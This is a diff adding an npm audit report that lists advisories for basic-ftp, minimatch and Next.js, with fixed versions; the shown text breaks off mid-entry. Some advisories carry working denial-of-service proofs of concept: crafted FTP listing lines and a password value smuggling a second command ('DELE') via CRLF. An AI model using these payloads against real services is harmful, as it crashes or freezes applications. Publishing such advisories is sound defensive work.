@@ -1,0 +1,451 @@
+{
+  "actions": [],
+  "advisories": {
+    "1240853": {
+      "findings": [
+        {
+          "version": "5.3.1",
+          "paths": [
+            "web>@lhci/cli>proxy-agent>pac-proxy-agent>get-uri>basic-ftp"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/patrickjuchli/basic-ftp/security/advisories/GHSA-c475-qrg2-pj4r\n- https://nvd.nist.gov/vuln/detail/CVE-2026-102990\n- https://github.com/patrickjuchli/basic-ftp/commit/d0d9e07c56e519587bb50532ac6eadbb0cb0cfe9\n- https://github.com/patrickjuchli/basic-ftp/releases/tag/v6.2.1\n- https://github.com/advisories/GHSA-c475-qrg2-pj4r",
+      "created": "2026-10-01T14:42:42.000Z",
+      "id": 1240853,
+      "npm_advisory_id": null,
+      "overview": "## Summary\n\n`Client.list()` parses the server's directory listing with the Unix-style parser in `parseListUnix.js`. Its `RE_LINE` regex has two adjacent `(\\S+(?:\\s\\S+)*)` groups (owner name, then group name) followed by a required numeric size group. When a line starts with a valid listing prefix but the tokens after it never satisfy the size and date fields, the engine backtracks over every way of splitting those tokens between the two groups before it can fail, so matching one line costs roughly O(n²) in the line's length.\n\nThe server whose directory a client lists controls that listing, so it can return one line that pins the Node.js event loop for as long as it likes. `parseList()` picks the parser from the last non-blank line only, then runs it on every line, so a normal line placed last selects the Unix parser and a crafted line earlier hits the quadratic match.\n\n## Proof of concept\n\n`npm i basic-ftp && node repro.js`:\n\n```js\nconst net = require(\"net\"), ftp = require(\"basic-ftp\");\nconst KB = Number(process.env.LINE_KB || 128);\nconst payload = \"-rw-r--r-- 1 \" + \"a \".repeat((KB * 1024 - 13) / 2) + \"!\";\nconst listing = payload + \"\\r\\n-rw-r--r-- 1 owner group 42 Jan 1 2020 file.txt\\r\\n\";\nconst server = net.createServer(c => {\n  c.setEncoding(\"latin1\"); c.write(\"220 ok\\r\\n\"); let buf = \"\";\n  c.on(\"data\", d => { buf += d; let i;\n    while ((i = buf.indexOf(\"\\r\\n\")) !== -1) {\n      const cmd = buf.slice(0, i).toUpperCase(); buf = buf.slice(i + 2);\n      if (cmd.startsWith(\"USER\")) c.write(\"331 .\\r\\n\");\n      else if (cmd.startsWith(\"PASS\")) c.write(\"230 .\\r\\n\");\n      else if (cmd.startsWith(\"FEAT\")) c.write(\"211-x\\r\\n UTF8\\r\\n211 End\\r\\n\");\n      else if (cmd.startsWith(\"EPSV\")) { const ds = net.createServer(s => { s.write(listing); s.end(); });\n        ds.listen(0, \"127.0.0.1\", () => c.write(`229 (|||${ds.address().port}|)\\r\\n`)); }\n      else if (cmd.startsWith(\"LIST\")) { c.write(\"150 .\\r\\n\"); setTimeout(() => c.write(\"226 .\\r\\n\"), 50); }\n      else c.write(\"200 .\\r\\n\"); } });\n});\nserver.listen(0, \"127.0.0.1\", async () => {\n  const client = new ftp.Client(0);\n  await client.access({ host: \"127.0.0.1\", port: server.address().port, user: \"x\", password: \"y\" });\n  let beats = 0; const hb = setInterval(() => beats++, 1000); const t = Date.now();\n  await client.list(); clearInterval(hb);\n  console.log(`list() blocked ${(Date.now() - t) / 1000}s; heartbeats fired: ${beats}`);\n  process.exit(0);\n});\n```\n\nPrints `list() blocked 39.75s; heartbeats fired: 0`, versus ~0.06s for a normal listing. The event loop is frozen the whole time. Cost is quadratic: 32 KB ≈ 2.4s, 64 KB ≈ 9.6s, 128 KB ≈ 39s. `maxListingBytes` defaults to 40 MB, so a single line can be far larger, and ~1 MB already blocks for tens of minutes.\n\n## Impact\n\nOne directory listing freezes the whole process, under default options, through the primary API. This is the same \"malicious FTP server causes client-side denial of service\" shape as GHSA-rp42-5vxx-qpwr, also in `Client.list()` and rated high. The byte cap added there bounds memory, not the parser's CPU cost.",
+      "reported_by": null,
+      "title": "basic-ftp: Quadratic-time CPU denial of service in Client.list() Unix directory-listing parser (RE_LINE backtracking)",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-102990"
+      ],
+      "access": "public",
+      "severity": "high",
+      "module_name": "basic-ftp",
+      "vulnerable_versions": "<=6.2.0",
+      "github_advisory_id": "GHSA-c475-qrg2-pj4r",
+      "recommendation": "Upgrade to version 6.2.1 or later",
+      "patched_versions": ">=6.2.1",
+      "updated": "2026-10-01T14:42:45.000Z",
+      "cvss": {
+        "score": 0,
+        "vectorString": null
+      },
+      "cwe": [
+        "CWE-1333"
+      ],
+      "url": "https://github.com/advisories/GHSA-c475-qrg2-pj4r"
+    },
+    "1244623": {
+      "findings": [
+        {
+          "version": "10.2.6",
+          "paths": [
+            "studio>@sanity/eslint-config-studio>@eslint-react/eslint-plugin>@eslint-react/shared>@typescript-eslint/utils>@typescript-eslint/typescript-estree>minimatch"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/isaacs/minimatch/security/advisories/GHSA-g3hv-75wg-m249\n- https://nvd.nist.gov/vuln/detail/CVE-2026-118764\n- https://github.com/isaacs/minimatch/commit/77a0f5c4b80bdc641c3c930a1d9edf5ad2db57f8\n- https://github.com/isaacs/minimatch/releases/tag/v11.0.1\n- https://github.com/isaacs/minimatch/commit/297b6c1a01f2410b3ba1ebed14ba222d0c3c1033\n- https://github.com/isaacs/minimatch/commit/fd0b3ab9cbc5bf1aff1c99f1f46e413c2b3340da\n- https://github.com/advisories/GHSA-g3hv-75wg-m249",
+      "created": "2026-10-30T23:09:55.000Z",
+      "id": 1244623,
+      "npm_advisory_id": null,
+      "overview": "minimatch 10.2.6 contains an attacker-controlled pattern amplification in firstPhasePreProcess() when optimizationLevel >= 2.\n\nresearcher: Reid Downing (b1nv0id)\nfiles: \n\n- src/index.ts: 690-770\n- src/index.ts: 780-796\n\nissue:\ninput-controlled growth of globParts during first-phase preprocessing, followed by quadratic second-phase processing.\n\nthe **/../ transformation clones a globparts entry and appends the clone to the same globparts array:\n```\nparts.splice(gs, 1)\nconst other = parts.slice(0)\nother[gs] = '**'\nglobParts.push(other)\n```\nthis occurs inside a do...while (didSomething) fixpoint loop, allowing generated entries to be processed again.\n\nthe expanded globparts array is subsequently processed by secondPhasePreProcess(), which performs pairwise comparisons:\n```\nfor (let i = 0; i < globParts.length - 1; i++) {\n  for (let j = i + 1; j < globParts.length; j++) {\n    this.partsMatch(...)\n  }\n}\n```\nan attacker who can supply a glob pattern can therefore cause additional pattern entries to be generated during preprocessing, followed by quadratic pairwise processing, resulting in excessive cpu and memory consumption.",
+      "reported_by": null,
+      "title": "minimatch has potential denial of service via globparts amplification",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-118764"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "minimatch",
+      "vulnerable_versions": ">=7.0.0 <11.0.1",
+      "github_advisory_id": "GHSA-g3hv-75wg-m249",
+      "recommendation": "Upgrade to version 11.0.1 or later",
+      "patched_versions": ">=11.0.1",
+      "updated": "2026-11-04T16:50:04.000Z",
+      "cvss": {
+        "score": 0,
+        "vectorString": null
+      },
+      "cwe": [
+        "CWE-405"
+      ],
+      "url": "https://github.com/advisories/GHSA-g3hv-75wg-m249"
+    },
+    "1246355": {
+      "findings": [
+        {
+          "version": "5.3.1",
+          "paths": [
+            "web>@lhci/cli>proxy-agent>pac-proxy-agent>get-uri>basic-ftp"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/patrickjuchli/basic-ftp/security/advisories/GHSA-5pm8-86m8-9m6r\n- https://github.com/patrickjuchli/basic-ftp/commit/a22664a45d889f7d281e5bdd212c68c0a58d0ae6\n- https://github.com/patrickjuchli/basic-ftp/releases/tag/v6.2.4\n- https://github.com/advisories/GHSA-5pm8-86m8-9m6r",
+      "created": "2026-11-12T21:42:12.000Z",
+      "id": 1246355,
+      "npm_advisory_id": null,
+      "overview": "### Summary\n\nbasic-ftp's MLSD directory-listing parser (src/parseListMLSD.ts) looks up fact-handler functions in a plain object literal keyed directly by fact names taken from the FTP server's response, with no validation. A directory-listing line containing the fact name \"__proto__\" resolves this lookup to Object.prototype (inherited, non-own, non-function) instead of undefined, so the \"not a function\" guard is bypassed and the code throws `TypeError: factHandler is not a function`.\n\nThis TypeError is not an FTPError, so it is not caught by Client.list()'s retry logic and propagates as a rejected promise out of list() and every API built on top of it (list, downloadToDir, uploadFromDir, clearWorkingDir, removeDir). Any FTP server the client connects to — or any on-path attacker on a plaintext (non-TLS) FTP session — can crash the calling application by returning one crafted line in a directory listing. If the application does not wrap every one of these calls in try/catch, the rejection is unhandled and crashes the Node.js process (default behavior since Node 15).\n\n### Details\n\nFile: src/parseListMLSD.ts\n```\nconst factHandlersByName: {[key: string]: FactHandler} = {\n    \"size\": parseSize,\n    \"sizd\": parseSize,\n    \"unique\": (value, info) => { info.uniqueID = value },\n    \"modify\": (value, info) => { ... },\n    \"type\": (value, info) => { ... },\n    \"unix.mode\": (value, info) => { ... },\n    ...\n}\n\nexport function parseLine(line: string): FileInfo | undefined {\n    const [ packedFacts, name ] = splitStringOnce(line, \" \")\n    ...\n    const facts = packedFacts.split(\";\")\n    for (const fact of facts) {\n        const [ factName, factValue ] = splitStringOnce(fact, \"=\")\n        if (!factValue) { continue }\n        const factHandler = factHandlersByName[factName.toLowerCase()]   // <-- unsafe lookup\n        if (!factHandler) { continue }\n        const result = factHandler(factValue, info)                     // <-- throws here\n        ...\n    }\n    return info\n}\n```\nfactHandlersByName is a plain `{}` object literal, so it inherits from Object.prototype. Property access does not distinguish own keys from inherited ones. When factName.toLowerCase() === \"__proto__\", the bracket lookup factHandlersByName[\"__proto__\"] returns Object.prototype itself — a truthy, non-undefined value — so the `if (!factHandler) continue` guard does not fire. The code then tries to call Object.prototype as a function: `factHandler(factValue, info)`, which throws `TypeError: factHandler is not a function`.\n\nThis line runs inside parseList() (src/parseList.ts), called synchronously from a `.map()` over every line of the listing, which in turn is called from Client._requestListWithCommand() -> Client.list() (src/Client.ts). list()'s only error handling is:\n```\n    catch (err) {\n        const shouldTryNext = err instanceof FTPError\n        if (!shouldTryNext) { throw err }\n        lastError = err\n    }\n```\nA plain TypeError is not an FTPError, so it is immediately rethrown instead of being retried or suppressed, and the Promise returned by list() rejects with it.\n\nAffected call paths (all eventually call Client.list()):\n- Client.list()\n- Client.downloadToDir() / _downloadFromWorkingDir()\n- Client.clearWorkingDir()\n- Client.removeDir()\n\nOnly \"__proto__\" triggers the crash this way; other reserved Object.prototype property names tested (\"constructor\", \"toString\", \"hasOwnProperty\", \"valueOf\", \"__defineGetter__\") happen to resolve to actual functions on Object.prototype, so they are called without throwing (silently ineffective, not a crash). This confirms the root cause is the use of an unguarded object literal as a dictionary keyed by untrusted server input, rather than something specific to one property.\n\n### Proof of concept\n\nPrerequisites: Node.js, a clone/checkout of basic-ftp, `npm install` then `npm run buildOnly` (or `npx tsc`) to produce dist/.\n\nStep 1 — Minimal reproduction of the parser bug alone:\n\n    node -e '\n    const { parseList } = require(\"./dist/parseList\");\n    parseList(\"__proto__=x;type=file;size=10; evil.txt\");\n    '\n\nExpected result:\n    Uncaught TypeError: factHandler is not a function\n        at parseLine (.../dist/parseListMLSD.js:...)\n\nStep 2 — End-to-end reproduction through the public Client API, proving a real FTP server can trigger this over the wire with no client modification:\n\n    Save as poc.js in the repo root and run `node poc.js`:\n\n    const net = require(\"net\")\n    const { Client } = require(\"./dist/index\")\n\n    const server = net.createServer(socket => {\n        socket.write(\"220 fake ftp ready\\r\\n\")\n        socket.on(\"data\", data => {\n            const cmd = data.toString().trim()\n            if (cmd.startsWith(\"USER\")) socket.write(\"230 ok\\r\\n\")\n            else if (cmd.startsWith(\"OPTS\") || cmd.startsWith(\"TYPE\") ||\n                     cmd.startsWith(\"STRU\") || cmd.startsWith(\"PBSZ\") ||\n                     cmd.startsWith(\"PROT\")) socket.write(\"200 ok\\r\\n\")\n            else if (cmd.startsWith(\"FEAT\")) socket.write(\"211-Features\\r\\n MLST type;size;\\r\\n211 End\\r\\n\")\n            else if (cmd.startsWith(\"EPSV\")) {\n                const dataServer = net.createServer(dsock => {\n                    // The malicious line: fact name \"__proto__\"\n                    dsock.end(\"__proto__=pwn;type=file;size=4; evil.txt\\r\\n\")\n                })\n                dataServer.listen(0, \"127.0.0.1\", () => {\n                    const p = dataServer.address().port\n                    socket.write(`229 Entering Extended Passive Mode (|||${p}|)\\r\\n`)\n                })\n            }\n            else if (cmd.startsWith(\"MLSD\") || cmd.startsWith(\"LIST\")) {\n                socket.write(\"150 Here comes the listing\\r\\n\")\n                setTimeout(() => socket.write(\"226 Listing complete\\r\\n\"), 50)\n            }\n            else socket.write(\"200 ok\\r\\n\")\n        })\n    })\n\n    server.listen(2121, \"127.0.0.1\", async () => {\n        const client = new Client()\n        try {\n            await client.access({ host: \"127.0.0.1\", port: 2121, user: \"a\", password: \"b\" })\n            const files = await client.list()\n            console.log(\"list() returned normally (unexpected):\", files)\n        } catch (err) {\n            console.log(\"client.list() threw:\", err.constructor.name, \"-\", err.message)\n        } finally {\n            client.close()\n            server.close()\n            process.exit(0)\n        }\n    })\n\nExpected output:\n\n    client.list() threw: TypeError - factHandler is not a function\n\nConfiguration notes:\n- No TLS, auth bypass, or special server config needed — this is a plain FTP (PASV/EPSV\n  text) session using the server's FEAT response to turn on MLSD, which is the common\n  path for any modern FTP server.\n- The same crash can be delivered via a LIST-fallback MLSD-shaped line too, since\n  parseList() auto-detects the format from the last listing line.\n- In a real application without a try/catch around list()/downloadToDir()/\n  clearWorkingDir()/removeDir(), this rejection is unhandled and terminates the\n  Node.js process by default (Node >=15 unhandledRejection behavior is \"throw\").\n\n### Impact\n\nType: Denial of Service (CWE-248: Uncaught Exception, enabled by CWE-1321-style unguarded dictionary lookup on an object literal).\n\nWho is impacted: Any application using basic-ftp's Client.list(), downloadToDir(), uploadFromDir() (via ensureDir/clearWorkingDir paths), clearWorkingDir(), or removeDir() against a server that is malicious, compromised, or reachable by an on-path attacker on a non-TLS FTP session. No authentication to the target server is required beyond whatever credentials the application already uses, and no user interaction is required — a single crafted directory-listing line is sufficient.\n\nConfidentiality: None. Integrity: None. Availability: High — unhandled rejection crashes the Node.js process by default, taking down the whole application/service, not just the FTP operation.",
+      "reported_by": null,
+      "title": "basic-ftp: Uncaught TypeError in MLSD directory-listing parser via __proto__ fact name causes DoS in Client.list()",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-126345"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "basic-ftp",
+      "vulnerable_versions": "<=6.2.3",
+      "github_advisory_id": "GHSA-5pm8-86m8-9m6r",
+      "recommendation": "Upgrade to version 6.2.4 or later",
+      "patched_versions": ">=6.2.4",
+      "updated": "2026-11-12T21:42:13.000Z",
+      "cvss": {
+        "score": 5.3,
+        "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L"
+      },
+      "cwe": [
+        "CWE-248",
+        "CWE-1321"
+      ],
+      "url": "https://github.com/advisories/GHSA-5pm8-86m8-9m6r"
+    },
+    "1246367": {
+      "findings": [
+        {
+          "version": "5.3.1",
+          "paths": [
+            "web>@lhci/cli>proxy-agent>pac-proxy-agent>get-uri>basic-ftp"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/patrickjuchli/basic-ftp/security/advisories/GHSA-r4jh-29pc-gfqr\n- https://github.com/patrickjuchli/basic-ftp/commit/0495b906bdf891e68806721b07b333dba65ec88e\n- https://github.com/patrickjuchli/basic-ftp/releases/tag/v6.2.3\n- https://github.com/advisories/GHSA-r4jh-29pc-gfqr",
+      "created": "2026-11-12T22:23:50.000Z",
+      "id": 1246367,
+      "npm_advisory_id": null,
+      "overview": "### Summary\n\nClient.login() calls FTPContext.send() from inside the control-socket data event handler. send() throws on CR, LF or NUL, and nothing catches the throw. A password containing \\r\\n therefore raises an uncaught exception and terminates the whole Node.js process. It does not reject the returned promise. Any application that passes untrusted input as the FTP password can be crashed remotely with one request. The same pattern exists in the REST/RETR path of downloadTo() when the remote path contains control characters.\n\n### Details\n\nThe CRLF guard (FTPContext.send, src/FtpContext.ts ~L233) correctly refuses to send commands containing \\r, \\n or \\0:\n```ts\nsend(command: string) {\n    if (/[\\r\\n\\0]/.test(command)) {\n        throw new Error(`Invalid command: Contains control characters. (${command})`);\n    }\n```\n\nThat works when send() is called from handle(), because it runs inside a Promise executor and the throw becomes a rejection. But in two places send() runs inside a response handler, which is called synchronously from the socket’s data event:\n\nClient.login() (src/Client.ts ~L246-248): after the server answers 331 to USER, the handler calls this.ftp.send(\"PASS \" + password). The USER command was already sent and is valid, so the password is only checked at this point. The call chain is socket.on(\"data\") → _onControlSocketData → _passToHandler → responseHandler → send() → throw. No try/catch exists anywhere in that chain, so it becomes an uncaughtException.\ndownloadTo() (src/transfer.ts ~L368-370): when startAt > 0, the initial command is REST n, which contains no user-controlled text. When the server answers 350, the handler calls config.ftp.send(\"RETR \" + config.remotePath). This remotePath was never checked before. A path with a control character throws in the data handler in the same way. (Found by code reading, not reproduced.)\n\nBecause the exception happens during data event dispatch, it can’t be handled with try/catch or .catch() around client.access() or downloadTo(). The application only survives if it has a global process.on(\"uncaughtException\") handler.\n\n### Proof of concept\n\nTested on Node.js v22.22.0 against basic-ftp 6.2.2 (built from source). It uses a minimal mock FTP server on localhost:\n\n```js\nconst net = require(\"net\")\nconst ftp = require(\"basic-ftp\")\n\nconst srv = net.createServer(s => {\n  s.write(\"220 hi\\r\\n\")\n  s.on(\"data\", d => {\n    const c = d.toString()\n    if (c.startsWith(\"USER\")) s.write(\"331 pw\\r\\n\")\n    else if (c.startsWith(\"PASS\")) s.write(\"230 ok\\r\\n\")\n    else s.write(\"200 ok\\r\\n\")\n  })\n})\n\nsrv.listen(0, async () => {\n  const c = new ftp.Client(2000)\n  try {\n    await c.access({\n      host: \"127.0.0.1\",\n      port: srv.address().port,\n      user: \"bob\",\n      password: \"x\\r\\nDELE important\"   // attacker-controlled value\n    })\n  } catch (e) {\n    console.log(\"rejected:\", e.message)  // never reached\n  }\n  console.log(\"handled gracefully\")      // never reached\n  process.exit(0)\n})\n```\nResult: the process terminates with an uncaught exception and neither catch nor the final console.log runs:\n```\nError: Invalid command: Contains control characters. (PASS x\nDELE important)\n    at FTPContext.send (dist/FtpContext.js:189:19)\n    at Object.responseHandler (dist/Client.js:186:26)\n    at FTPContext._passToHandler (dist/FtpContext.js:322:24)\n    at FTPContext._onControlSocketData (dist/FtpContext.js:312:18)\n    at Socket.<anonymous> (dist/FtpContext.js:133:44)\n```\nThe server in the PoC is benign. Any normal FTP server that replies 331 to USER triggers the same crash.\n\n### Impact\n\nDenial of service (uncaught exception, process termination), CWE-248.\n\nIt affects applications that pass untrusted or user-influenced values as the FTP password, or as the remote path of a resumed download. Examples are web apps or services that let users enter their own FTP credentials, or file-transfer or backup tools driven by user-supplied paths. One request crashes the whole Node.js process and every other client it serves. It needs no authentication to the FTP server and no special server behaviour. The attacker only needs control over the string. Confidentiality and integrity are not affected, and the CRLF guard still blocks command injection.\n\nSuggested fix:\n\nIn FTPContext._passToHandler(), wrap the handler call in a try/catch that rejects the task and calls closeWithError(err).\nValidate password in login(), and remotePath in _downloadToStream(), before any I/O and reject early.",
+      "reported_by": null,
+      "title": "basic-ftp: Uncaught exception crashes the Node.js process when a password (or resumed-download path) contains CR/LF",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-126346"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "basic-ftp",
+      "vulnerable_versions": "<=6.2.2",
+      "github_advisory_id": "GHSA-r4jh-29pc-gfqr",
+      "recommendation": "Upgrade to version 6.2.3 or later",
+      "patched_versions": ">=6.2.3",
+      "updated": "2026-11-12T22:23:50.000Z",
+      "cvss": {
+        "score": 5.9,
+        "vectorString": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H"
+      },
+      "cwe": [
+        "CWE-248",
+        "CWE-755"
+      ],
+      "url": "https://github.com/advisories/GHSA-r4jh-29pc-gfqr"
+    },
+    "1247486": {
+      "findings": [
+        {
+          "version": "16.4.3",
+          "paths": [
+            "web>next"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/vercel/next.js/security/advisories/GHSA-mfr8-8qww-v76h\n- https://github.com/vercel/next.js/commit/d605874e5a4b8b6b7dca1b6e07bcabb44d0e2e5b\n- https://github.com/vercel/next.js/releases/tag/v16.4.5\n- https://nextjs.org/blog/november-2026-security-release\n- https://github.com/advisories/GHSA-mfr8-8qww-v76h",
+      "created": "2026-11-16T18:51:22.000Z",
+      "id": 1247486,
+      "npm_advisory_id": null,
+      "overview": "Next.js applications with `'use cache'` can disclose cached data across root params when the same `'use cache'` function is called both directly during rendering and through `unstable_cache()`, and that function reads a root param. Root params are route parameters of the root layout, and applications commonly use them to scope data, for example per locale.\n\nDuring a cold process start, a cross-request deduplication race allowed an `unstable_cache()` call to join the in-flight fill of a concurrent direct call and receive its result, bypassing the root param check that would normally reject it. `unstable_cache()` then stored that result under a cache key without root params, so subsequent requests for other root param values received the same entry until it is revalidated or evicted. Cached data produced for one root param value is returned to requests for other values.\n\nExploitation requires the `unstable_cache()` request to arrive while the function's first fill after a process start is still in flight. Outside this race, the nesting already throws an error: `'use cache' inside unstable_cache() is unsupported`, and avoiding it is a complete workaround.",
+      "reported_by": null,
+      "title": "Next.js: Information disclosure across root params when a 'use cache' function is called through unstable_cache()",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-119790"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "next",
+      "vulnerable_versions": ">=16.3.0 <=16.4.4",
+      "github_advisory_id": "GHSA-mfr8-8qww-v76h",
+      "recommendation": "Upgrade to version 16.4.5 or later",
+      "patched_versions": ">=16.4.5",
+      "updated": "2026-11-16T18:51:23.000Z",
+      "cvss": {
+        "score": 0,
+        "vectorString": null
+      },
+      "cwe": [
+        "CWE-362"
+      ],
+      "url": "https://github.com/advisories/GHSA-mfr8-8qww-v76h"
+    },
+    "1247712": {
+      "findings": [
+        {
+          "version": "16.4.3",
+          "paths": [
+            "web>next"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/vercel/next.js/security/advisories/GHSA-vc7v-qv4w-wrv8\n- https://nvd.nist.gov/vuln/detail/CVE-2026-119351\n- https://github.com/vercel/next.js/commit/80c96ede21798d4ad54da12fe50d5b00a09b06e3\n- https://github.com/vercel/next.js/releases/tag/v16.4.5\n- https://nextjs.org/blog/november-2026-security-release\n- https://github.com/advisories/GHSA-vc7v-qv4w-wrv8",
+      "created": "2026-11-17T16:13:26.000Z",
+      "id": 1247712,
+      "npm_advisory_id": null,
+      "overview": "With Cache Components enabled, an outer `'use cache'` function can be keyed incorrectly even when its inner `'use cache'` call generates a fresh entry. If the inner function reads a root param (via `next/root-params`) and returns a value that still contains pending promises — for example an object with data that is ready immediately alongside slower data — React Flight delivers the ready portion to the outer function before the inner entry has finished publishing its root param dependencies. The outer function can then finish, and its cache entry is persisted under a key that omits that root param. The entry is written once and reused for all root param values, so a response for one root param value can serve content produced for a different value. Entries written this way can also ignore tag invalidation and cache lifetimes of the nested caches they consumed.\n\nWhat values are leaked cannot be attacker controlled. Which value's content is served depends only on which invocation wrote the entry first.\n\nThis is a variant of https://github.com/advisories/GHSA-h694-7cp9-m8p3 that the fix for that advisory does not cover: it does not require the inner call to be served from an existing entry, and it does not depend on a slow cache handler.",
+      "reported_by": null,
+      "title": "Next.js: Cache leak across root param values in nested 'use cache' functions via delayed inner stream metadata",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-119351"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "next",
+      "vulnerable_versions": ">=16.2.0 <=16.4.4",
+      "github_advisory_id": "GHSA-vc7v-qv4w-wrv8",
+      "recommendation": "Upgrade to version 16.4.5 or later",
+      "patched_versions": ">=16.4.5",
+      "updated": "2026-11-17T16:13:27.000Z",
+      "cvss": {
+        "score": 0,
+        "vectorString": null
+      },
+      "cwe": [
+        "CWE-362"
+      ],
+      "url": "https://github.com/advisories/GHSA-vc7v-qv4w-wrv8"
+    },
+    "1248078": {
+      "findings": [
+        {
+          "version": "16.4.3",
+          "paths": [
+            "web>next"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/vercel/next.js/security/advisories/GHSA-7qx7-33qx-rqx2\n- https://nvd.nist.gov/vuln/detail/CVE-2026-119347\n- https://github.com/vercel/next.js/commit/4f133352e639589ad9872b9b55307b89b258e41b\n- https://github.com/vercel/next.js/commit/e66e656e7d423a828bdca5f87e82cef7038c57a6\n- https://github.com/vercel/next.js/releases/tag/v15.5.29\n- https://github.com/vercel/next.js/releases/tag/v16.4.5\n- https://nextjs.org/blog/november-2026-security-release\n- https://github.com/advisories/GHSA-7qx7-33qx-rqx2",
+      "created": "2026-11-19T22:23:06.000Z",
+      "id": 1248078,
+      "npm_advisory_id": null,
+      "overview": "On self-hosted deployments, the Next.js image optimizer (`/_next/image`) can be made to process an attacker-supplied SVG even when SVG support is disabled with `dangerouslyAllowSVG: false` (the default). This reaches an SVG parser the application intended to keep disabled, increasing exposure to denial of service and SVG decoder vulnerabilities.",
+      "reported_by": null,
+      "title": "Next.js: SVG rejection bypass in the image optimization",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-119347"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "next",
+      "vulnerable_versions": ">=16.0.0 <=16.4.4",
+      "github_advisory_id": "GHSA-7qx7-33qx-rqx2",
+      "recommendation": "Upgrade to version 16.4.5 or later",
+      "patched_versions": ">=16.4.5",
+      "updated": "2026-11-19T22:23:37.000Z",
+      "cvss": {
+        "score": 0,
+        "vectorString": null
+      },
+      "cwe": [
+        "CWE-1287"
+      ],
+      "url": "https://github.com/advisories/GHSA-7qx7-33qx-rqx2"
+    },
+    "1248080": {
+      "findings": [
+        {
+          "version": "16.4.3",
+          "paths": [
+            "web>next"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/vercel/next.js/security/advisories/GHSA-f3mh-rxg3-f5g2\n- https://nvd.nist.gov/vuln/detail/CVE-2026-119346\n- https://github.com/vercel/next.js/commit/809be725f033ec7aa4c658ba2b7a084cb039d1f2\n- https://github.com/vercel/next.js/commit/9fc04bd869ded4900bed7d069832aa2c5f56fa29\n- https://github.com/vercel/next.js/releases/tag/v15.5.29\n- https://github.com/vercel/next.js/releases/tag/v16.4.5\n- https://nextjs.org/blog/november-2026-security-release\n- https://github.com/advisories/GHSA-f3mh-rxg3-f5g2",
+      "created": "2026-11-19T22:23:21.000Z",
+      "id": 1248080,
+      "npm_advisory_id": null,
+      "overview": "Next.js applications that set cookies through `NextResponse` on Edge runtime routes — App Router route handlers and Pages Router Edge API routes — send an internal `x-middleware-set-cookie` header in the public response, duplicating the cookie value and its attributes. This makes HttpOnly cookies, such as session tokens, readable by JavaScript running on the same origin when an application sets a sensitive cookie on an affected response.",
+      "reported_by": null,
+      "title": "Next.js: HttpOnly cookie exposure through internal response header on Next.js Edge runtime routes",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-119346"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "next",
+      "vulnerable_versions": ">=16.0.0 <=16.4.4",
+      "github_advisory_id": "GHSA-f3mh-rxg3-f5g2",
+      "recommendation": "Upgrade to version 16.4.5 or later",
+      "patched_versions": ">=16.4.5",
+      "updated": "2026-11-19T22:23:37.000Z",
+      "cvss": {
+        "score": 0,
+        "vectorString": null
+      },
+      "cwe": [
+        "CWE-200",
+        "CWE-201"
+      ],
+      "url": "https://github.com/advisories/GHSA-f3mh-rxg3-f5g2"
+    },
+    "1248083": {
+      "findings": [
+        {
+          "version": "16.4.3",
+          "paths": [
+            "web>next"
+          ]
+        }
+      ],
+      "found_by": null,
+      "deleted": null,
+      "references": "- https://github.com/vercel/next.js/security/advisories/GHSA-pc58-hwjq-p385\n- https://nvd.nist.gov/vuln/detail/CVE-2026-119348\n- https://github.com/vercel/next.js/commit/2842833be3a5a1e5fef0c5fb8c96df74742eef2a\n- https://github.com/vercel/next.js/commit/848ec29a3fbe68c02edb022efe19b04356997c32\n- https://github.com/vercel/next.js/releases/tag/v15.5.29\n- https://github.com/vercel/next.js/releases/tag/v16.4.5\n- https://nextjs.org/blog/november-2026-security-release\n- https://github.com/advisories/GHSA-pc58-hwjq-p385",
+      "created": "2026-11-19T22:20:34.000Z",
+      "id": 1248083,
+      "npm_advisory_id": null,
+      "overview": "Self-hosted Next.js applications (App Router route handlers and the fetch cache) that return a fetched upstream response unchanged can emit a response whose declared framing does not match the body actually sent. When such an application sits behind an HTTP/1.1 reverse proxy that permits pipelined response queueing, a crafted upstream response can desynchronize responses between clients, enabling response injection and disclosure of other clients' responses.",
+      "reported_by": null,
+      "title": "Next.js: Cross-client response injection and disclosure in self-hosted Next.js applications forwarding fetched responses",
+      "metadata": null,
+      "cves": [
+        "CVE-2026-119348"
+      ],
+      "access": "public",
+      "severity": "moderate",
+      "module_name": "next",
+      "vulnerable_versions": ">=16.0.0 <=16.4.4",
+      "github_advisory_id": "GHSA-pc58-hwjq-p385",
+      "recommendation": "Upgrade to version 16.4.5 or later",
+      "patched_versions": ">=16.4.5",
+      "updated": "2026-11-19T22:20:35.000Z",
+      "cvss": {
+        "score": 0,
+        "vectorString": null
+      },
+      "cwe": [
+        "CWE-444"
+      ],
+      "url": "https://github.com/advisories/GHSA-pc58-hwjq-p385"
+    },
+    "1248084": {
+      "findings": [
+        {
+          "version": "16.4.3",
+          "paths": [
+            "web>next"
+          ]
+        }
+      ],
